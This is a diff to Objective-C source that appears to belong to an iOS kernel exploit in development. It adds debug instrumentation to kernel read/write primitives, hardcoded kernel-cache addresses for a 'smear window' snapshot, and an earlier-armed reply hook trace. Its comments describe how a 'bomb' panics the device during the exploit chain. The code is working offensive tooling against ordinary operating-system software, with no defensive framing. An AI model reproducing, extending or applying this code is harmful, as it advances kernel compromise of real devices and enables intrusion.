@@ -45,15 +45,23 @@ static const NSTimeInterval kKeepAlivePingIntervalSeconds = 5.0;
 static const NSTimeInterval kWatchdogIntervalSeconds = 1.0;
 // beta47 instrument B (handle-hunt candidate 2 recon):
 // docs/plan-handle-hunt.md. The family-B bomb's kfree address is a static
-// __DATA pointer (KC base + 0x4883558, the all-zero region between
-// metaClass symbols; smear family 0xb887368-0xb887958). Snapshot the whole
-// link-VA window 0xfffffe000b887000-0xfffffe000b887a00 twice inside begin
-// (S1 after the _primitives switch, S2 after rehint); every non-zero qword
-// and the S1->S2 diff shows what the carrier's redirect engine writes
-// driver-side, and when. Device VA = link VA + self.slide.
-static const uint64_t kSmearWindowLinkStart = 0xfffffe000b887000ULL;
+// __DATA pointer (KC base + 0x4883558; smear family 0xb887368-0xb887958).
+// Snapshot the link-VA window twice inside begin (S1 after the _primitives
+// switch, S2 after rehint); every non-zero qword and the S1->S2 diff shows
+// what the carrier's redirect engine writes driver-side, and when. Device
+// VA = link VA + self.slide. beta48: the window is narrowed to the smear
+// family itself (0xb887300-0xb887a00, 112 windows) -- panic #16 (run 1 of
+// beta47) showed the bomb detonates at far=x8=0xb887368 inside it, and the
+// full 0xa00 window's 160-window retarget storm (~2 min, ~0.7 s/window) ran
+// past the bomb before its first emit line could land.
+static const uint64_t kSmearWindowLinkStart = 0xfffffe000b887300ULL;
 static const uint64_t kSmearWindowLinkEnd = 0xfffffe000b887a00ULL;
 static const NSUInteger kSmearLogCap = 40;
+// Progress heartbeat every 32 windows (~22 s): a stalled read must be
+// distinguishable from a slow one in the chain log. Set only around the
+// S1/S2 snapshots (main thread, before the watchdog starts).
+static const NSUInteger kSmearProgressStride = 32;
+static NSString *sKRWSmearProgressTag;
 static const uint64_t kBulkSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 #if !KRW_SETUP_ONLY
@@ -498,6 +506,20 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         .write = KRWSessionWrite,
     };
 
+    // beta47 instrument A (candidate 1): arm the connection reply hook's
+    // trace HERE, before the S1 snapshot -- the hook was installed in
+    // startForTarget, and the snapshot's retarget storm generates the
+    // richest reply sample. beta47 armed the trace after S1; the bomb
+    // (panic #16, carrier-ready +~160 s under the storm) killed the app
+    // before S1 finished, so no REPLY line ever landed. Armed first, every
+    // reply line survives the bomb (the chain log is fsync-durable).
+    __weak typeof(self) replyTraceSelf = self;
+    [_transport setReplyTraceBlock:^(NSString *line) {
+        [replyTraceSelf emit:line];
+    }];
+    [self emit:[NSString stringWithFormat:@"KRW REPLY HOOK %@",
+        [_transport replyHookStatus]]];
+
     // beta47 instrument B (S1): the smear-window baseline, right after the
     // primitives switch. S2 lands after rehint; the diff timestamps the
     // driver-side victim write (docs/plan-handle-hunt.md).
@@ -550,16 +572,6 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         __strong typeof(weakSelf) self = weakSelf;
         [self emit:line];
     };
-    // beta47 instrument A (candidate 1): arm the connection reply hook's
-    // trace. The hook was installed in startForTarget; carrier-prep replies
-    // forwarded silently before this point (trace nil), post-begin replies
-    // are the sample -- a nonzero handle on any err=53 reply is the answer.
-    __weak typeof(self) replyTraceSelf = self;
-    [_transport setReplyTraceBlock:^(NSString *line) {
-        [replyTraceSelf emit:line];
-    }];
-    [self emit:[NSString stringWithFormat:@"KRW REPLY HOOK %@",
-        [_transport replyHookStatus]]];
     // Re-send the session hint with the trace block live: the carrier-prep
     // loads (seq 1-159) fired the first hint silently (beta23: zero HINT
     // lines despite the hook being in the load path).
@@ -1009,6 +1021,9 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     NSMutableData *snapshot = [NSMutableData dataWithLength:length];
     const uint64_t base = kSmearWindowLinkStart + self.slide;
     NSError *error = nil;
+    [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ start base=%@",
+        tag, KRWHex64(base)]];
+    sKRWSmearProgressTag = tag;
     if (![self bulkReadAtAddress:base output:snapshot.mutableBytes
                             size:length error:&error]) {
         [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ read failed %@",
@@ -1064,6 +1079,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
             }
         }
     }
+    sKRWSmearProgressTag = nil;
     return snapshot;
 }
 
@@ -1141,6 +1157,12 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         }
         memcpy(destination, (const uint8_t *)words + sourceOffset, amount);
         ++_bulk.windowCount;
+        if (sKRWSmearProgressTag &&
+            _bulk.windowCount % kSmearProgressStride == 0) {
+            [self emit:[NSString stringWithFormat:
+                @"KRW SMEAR %@ progress %lu windows", sKRWSmearProgressTag,
+                (unsigned long)_bulk.windowCount]];
+        }
         destination += amount;
         cursor += amount;
         remaining -= amount;
